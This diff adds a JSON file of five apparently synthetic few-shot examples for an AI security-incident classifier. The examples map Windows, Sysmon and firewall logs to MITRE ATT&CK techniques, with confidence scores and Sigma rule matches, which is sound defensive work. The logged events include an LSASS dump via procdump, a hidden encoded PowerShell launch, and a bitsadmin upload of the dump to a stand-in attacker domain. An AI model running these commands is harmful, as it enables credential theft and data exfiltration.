@@ -1,0 +1,281 @@
+[
+  {
+    "description": "T1078 — Valid Accounts (Initial Access): failed RDP attempts from Tor IP followed by successful login with service account",
+    "user": {
+      "incident_id": "FS-EX-001",
+      "events": [
+        {
+          "event_id": "ex1-fail1",
+          "timestamp": "2026-04-01T06:12:10Z",
+          "source_system": "WindowsSecurity",
+          "event_type": "authentication",
+          "severity": "medium",
+          "entities": { "user": "svc_backup", "host": "WS-042", "ip_source": "185.220.101.45" },
+          "raw_data": { "EventID": 4625, "LogonType": 10, "LogonProcessName": "NtLmSsp", "FailureReason": "%%2313" },
+          "tags": []
+        },
+        {
+          "event_id": "ex1-fail2",
+          "timestamp": "2026-04-01T06:13:44Z",
+          "source_system": "WindowsSecurity",
+          "event_type": "authentication",
+          "severity": "medium",
+          "entities": { "user": "svc_backup", "host": "WS-042", "ip_source": "185.220.101.45" },
+          "raw_data": { "EventID": 4625, "LogonType": 10, "LogonProcessName": "NtLmSsp", "FailureReason": "%%2313" },
+          "tags": []
+        },
+        {
+          "event_id": "ex1-success",
+          "timestamp": "2026-04-01T06:14:22Z",
+          "source_system": "WindowsSecurity",
+          "event_type": "authentication",
+          "severity": "high",
+          "entities": { "user": "svc_backup", "host": "WS-042", "ip_source": "185.220.101.45" },
+          "raw_data": { "EventID": 4624, "LogonType": 10, "LogonProcessName": "NtLmSsp", "ip_reputation": "TOR_EXIT_NODE" },
+          "tags": []
+        }
+      ],
+      "rag_context": "MITRE T1078: Adversaries may obtain and abuse credentials of existing accounts. Service accounts are high-value targets because they often have elevated privileges without MFA enforcement."
+    },
+    "assistant": {
+      "incident_id": "FS-EX-001",
+      "classification_timestamp": "2026-04-01T06:15:00Z",
+      "overall_confidence": 0.91,
+      "steps": [
+        {
+          "step_id": 1,
+          "tactic": "InitialAccess",
+          "technique_id": "T1078",
+          "technique_name": "Valid Accounts",
+          "confidence": 0.91,
+          "evidence_event_ids": ["ex1-fail1", "ex1-fail2", "ex1-success"],
+          "missing_evidence": ["MFA bypass confirmation", "prior phishing or credential-stuffing hit that yielded the password"],
+          "rationale": "Two failed then one successful RDP logon (LogonType=10) from Tor exit node 185.220.101.45 using service account svc_backup (ex1-success). The pattern of repeated failed attempts followed by success is consistent with credential guessing or prior password theft."
+        }
+      ],
+      "sigma_rule_matches": []
+    }
+  },
+  {
+    "description": "T1059.001 — PowerShell (Execution): explorer.exe spawning PowerShell with -EncodedCommand, Sysmon corroboration",
+    "user": {
+      "incident_id": "FS-EX-002",
+      "events": [
+        {
+          "event_id": "ex2-ps-spawn",
+          "timestamp": "2026-04-01T06:16:05Z",
+          "source_system": "WindowsSecurity",
+          "event_type": "process_creation",
+          "severity": "high",
+          "entities": { "user": "svc_backup", "host": "WS-042", "process": "powershell.exe" },
+          "raw_data": { "EventID": 4688, "ParentProcessName": "C:\\Windows\\explorer.exe", "NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -NoP -NonI -W Hidden -Enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0AA==" },
+          "tags": []
+        },
+        {
+          "event_id": "ex2-ps-sysmon",
+          "timestamp": "2026-04-01T06:16:05Z",
+          "source_system": "Sysmon",
+          "event_type": "process_creation",
+          "severity": "high",
+          "entities": { "user": "svc_backup", "host": "WS-042", "process": "powershell.exe" },
+          "raw_data": { "EventID": 1, "ParentImage": "C:\\Windows\\explorer.exe", "Image": "powershell.exe", "CommandLine": "powershell.exe -NoP -NonI -W Hidden -Enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0AA==", "Hashes": "SHA256=9f86d081884c7d659a2feaa0c55ad015" },
+          "tags": []
+        }
+      ],
+      "rag_context": "MITRE T1059.001: Adversaries may abuse PowerShell commands and scripts for execution. -EncodedCommand (-Enc) flag is used to pass Base64-encoded commands, a common obfuscation technique. Sigma rule 'Suspicious PowerShell Encoded Command' detects -Enc or -EncodedCommand in CommandLine."
+    },
+    "assistant": {
+      "incident_id": "FS-EX-002",
+      "classification_timestamp": "2026-04-01T06:17:00Z",
+      "overall_confidence": 0.88,
+      "steps": [
+        {
+          "step_id": 1,
+          "tactic": "Execution",
+          "technique_id": "T1059.001",
+          "technique_name": "PowerShell",
+          "confidence": 0.88,
+          "evidence_event_ids": ["ex2-ps-spawn", "ex2-ps-sysmon"],
+          "missing_evidence": ["Decoded Base64 payload content to confirm malicious intent", "network connection from the PowerShell process"],
+          "rationale": "explorer.exe spawned PowerShell with -NoP -NonI -W Hidden -Enc flags (ex2-ps-spawn), a canonical PowerShell obfuscation pattern. Sysmon EventID 1 (ex2-ps-sysmon) corroborates with full command line and binary hash."
+        }
+      ],
+      "sigma_rule_matches": [
+        {
+          "rule_id": "sigma-ps-encoded",
+          "title": "Suspicious PowerShell Encoded Command",
+          "matched_event_ids": ["ex2-ps-spawn", "ex2-ps-sysmon"]
+        }
+      ]
+    }
+  },
+  {
+    "description": "T1003.001 — LSASS Memory (Credential Access): procdump targeting lsass, Sysmon process access event, Defender alert",
+    "user": {
+      "incident_id": "FS-EX-003",
+      "events": [
+        {
+          "event_id": "ex3-procdump-spawn",
+          "timestamp": "2026-04-01T06:19:30Z",
+          "source_system": "WindowsSecurity",
+          "event_type": "process_creation",
+          "severity": "critical",
+          "entities": { "user": "svc_backup", "host": "WS-042", "process": "procdump64.exe" },
+          "raw_data": { "EventID": 4688, "ParentProcessName": "cmd.exe", "NewProcessName": "C:\\Windows\\Temp\\procdump64.exe", "CommandLine": "procdump64.exe -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp" },
+          "tags": []
+        },
+        {
+          "event_id": "ex3-lsass-access",
+          "timestamp": "2026-04-01T06:19:31Z",
+          "source_system": "Sysmon",
+          "event_type": "process_access",
+          "severity": "critical",
+          "entities": { "host": "WS-042", "process": "procdump64.exe" },
+          "raw_data": { "EventID": 10, "SourceImage": "C:\\Windows\\Temp\\procdump64.exe", "TargetImage": "C:\\Windows\\System32\\lsass.exe", "GrantedAccess": "0x1fffff" },
+          "tags": []
+        },
+        {
+          "event_id": "ex3-defender-alert",
+          "timestamp": "2026-04-01T06:19:35Z",
+          "source_system": "DefenderForEndpoint",
+          "event_type": "alert",
+          "severity": "critical",
+          "entities": { "host": "WS-042", "process": "procdump64.exe" },
+          "raw_data": { "alertId": "da-1001", "title": "LSASS credential dumping via procdump", "mitreTechniques": ["T1003.001"], "severity": "High" },
+          "tags": []
+        }
+      ],
+      "rag_context": "MITRE T1003.001: Adversaries may attempt to access credential material stored in LSASS. Tools like Mimikatz and ProcDump are commonly used. Sigma rule 'LSASS Memory Dump via Procdump' detects procdump.exe with -ma lsass.exe arguments."
+    },
+    "assistant": {
+      "incident_id": "FS-EX-003",
+      "classification_timestamp": "2026-04-01T06:20:00Z",
+      "overall_confidence": 0.95,
+      "steps": [
+        {
+          "step_id": 1,
+          "tactic": "CredentialAccess",
+          "technique_id": "T1003.001",
+          "technique_name": "LSASS Memory",
+          "confidence": 0.95,
+          "evidence_event_ids": ["ex3-procdump-spawn", "ex3-lsass-access", "ex3-defender-alert"],
+          "missing_evidence": ["Contents of lsass.dmp confirming successful credential extraction", "subsequent use of harvested credentials on another host"],
+          "rationale": "procdump64.exe invoked with -ma lsass.exe from a Temp folder (ex3-procdump-spawn), Sysmon EventID 10 shows GrantedAccess 0x1fffff (PROCESS_ALL_ACCESS) on lsass.exe (ex3-lsass-access), and Defender explicitly alerted on T1003.001 (ex3-defender-alert). Three independent sensors confirm LSASS credential dumping."
+        }
+      ],
+      "sigma_rule_matches": [
+        {
+          "rule_id": "sigma-lsass-procdump",
+          "title": "LSASS Memory Dump via Procdump",
+          "matched_event_ids": ["ex3-procdump-spawn", "ex3-lsass-access"]
+        }
+      ]
+    }
+  },
+  {
+    "description": "T1021.001 — Remote Desktop Protocol (Lateral Movement): internal RDP from compromised workstation to database server",
+    "user": {
+      "incident_id": "FS-EX-004",
+      "events": [
+        {
+          "event_id": "ex4-rdp-login-server",
+          "timestamp": "2026-04-01T06:25:10Z",
+          "source_system": "WindowsSecurity",
+          "event_type": "authentication",
+          "severity": "critical",
+          "entities": { "user": "svc_backup", "host": "SRV-DB-01", "ip_source": "10.0.1.42" },
+          "raw_data": { "EventID": 4624, "LogonType": 10, "WorkstationName": "WS-042", "IpAddress": "10.0.1.42", "SubjectUserName": "svc_backup" },
+          "tags": []
+        },
+        {
+          "event_id": "ex4-fw-rdp-internal",
+          "timestamp": "2026-04-01T06:25:09Z",
+          "source_system": "Firewall",
+          "event_type": "network_connection",
+          "severity": "high",
+          "entities": { "host": "WS-042", "ip_source": "10.0.1.42", "ip_destination": "10.0.1.10" },
+          "raw_data": { "action": "ALLOW", "protocol": "TCP", "dst_port": 3389, "direction": "INTERNAL", "bytes_sent": 45000 },
+          "tags": []
+        }
+      ],
+      "rag_context": "MITRE T1021.001: Adversaries may use RDP to move laterally between systems. Workstation-to-server RDP with a service account is anomalous. Sigma rule 'RDP Login from Uncommon Internal Source' detects LogonType=10 from a workstation IP to a server."
+    },
+    "assistant": {
+      "incident_id": "FS-EX-004",
+      "classification_timestamp": "2026-04-01T06:26:00Z",
+      "overall_confidence": 0.92,
+      "steps": [
+        {
+          "step_id": 1,
+          "tactic": "LateralMovement",
+          "technique_id": "T1021.001",
+          "technique_name": "Remote Desktop Protocol",
+          "confidence": 0.92,
+          "evidence_event_ids": ["ex4-rdp-login-server", "ex4-fw-rdp-internal"],
+          "missing_evidence": ["Process creation events on SRV-DB-01 immediately after RDP login confirming attacker activity", "screen recording of the RDP session"],
+          "rationale": "RDP logon (LogonType=10) to SRV-DB-01 from workstation WS-042 (10.0.1.42) using svc_backup (ex4-rdp-login-server). Firewall confirms internal TCP/3389 session (ex4-fw-rdp-internal). Workstation-to-server RDP using a service account is strongly anomalous in this environment."
+        }
+      ],
+      "sigma_rule_matches": [
+        {
+          "rule_id": "sigma-rdp-lateral",
+          "title": "RDP Login from Uncommon Internal Source",
+          "matched_event_ids": ["ex4-rdp-login-server"]
+        }
+      ]
+    }
+  },
+  {
+    "description": "T1041 — Exfiltration Over C2 Channel (Exfiltration): large HTTPS upload to suspicious young domain via bitsadmin",
+    "user": {
+      "incident_id": "FS-EX-005",
+      "events": [
+        {
+          "event_id": "ex5-bitsadmin-upload",
+          "timestamp": "2026-04-01T06:30:05Z",
+          "source_system": "Sysmon",
+          "event_type": "process_creation",
+          "severity": "critical",
+          "entities": { "host": "WS-042", "process": "bitsadmin.exe" },
+          "raw_data": { "EventID": 1, "Image": "C:\\Windows\\System32\\bitsadmin.exe", "CommandLine": "bitsadmin /transfer exfil /upload https://cdn-delivery-fast.net/upload C:\\Windows\\Temp\\lsass.dmp", "ParentImage": "cmd.exe" },
+          "tags": []
+        },
+        {
+          "event_id": "ex5-fw-exfil",
+          "timestamp": "2026-04-01T06:30:10Z",
+          "source_system": "Firewall",
+          "event_type": "network_connection",
+          "severity": "critical",
+          "entities": { "host": "WS-042", "ip_destination": "104.21.77.214", "domain": "cdn-delivery-fast.net" },
+          "raw_data": { "action": "ALLOW", "protocol": "HTTPS", "dst_port": 443, "bytes_sent": 52428800, "bytes_received": 1024, "domain_age_days": 14 },
+          "tags": []
+        }
+      ],
+      "rag_context": "MITRE T1041: Adversaries may steal data by exfiltrating it over an existing C2 channel. BITS transfers to external domains are a known evasion technique. Sigma rule 'BITS Transfer to External Domain' detects bitsadmin /upload to non-corporate domains."
+    },
+    "assistant": {
+      "incident_id": "FS-EX-005",
+      "classification_timestamp": "2026-04-01T06:31:00Z",
+      "overall_confidence": 0.90,
+      "steps": [
+        {
+          "step_id": 1,
+          "tactic": "Exfiltration",
+          "technique_id": "T1041",
+          "technique_name": "Exfiltration Over C2 Channel",
+          "confidence": 0.90,
+          "evidence_event_ids": ["ex5-bitsadmin-upload", "ex5-fw-exfil"],
+          "missing_evidence": ["DLP alert confirming the content of the uploaded file contained sensitive credential material", "WHOIS registration data confirming cdn-delivery-fast.net is attacker-controlled"],
+          "rationale": "bitsadmin.exe used with /upload flag targeting cdn-delivery-fast.net to exfiltrate lsass.dmp (ex5-bitsadmin-upload). Firewall shows 50 MB sent vs 1 KB received to a 14-day-old domain (ex5-fw-exfil) — highly asymmetric byte ratio is a definitive exfiltration pattern."
+        }
+      ],
+      "sigma_rule_matches": [
+        {
+          "rule_id": "sigma-bits-exfil",
+          "title": "BITS Transfer to External Domain",
+          "matched_event_ids": ["ex5-bitsadmin-upload"]
+        }
+      ]
+    }
+  }
+]
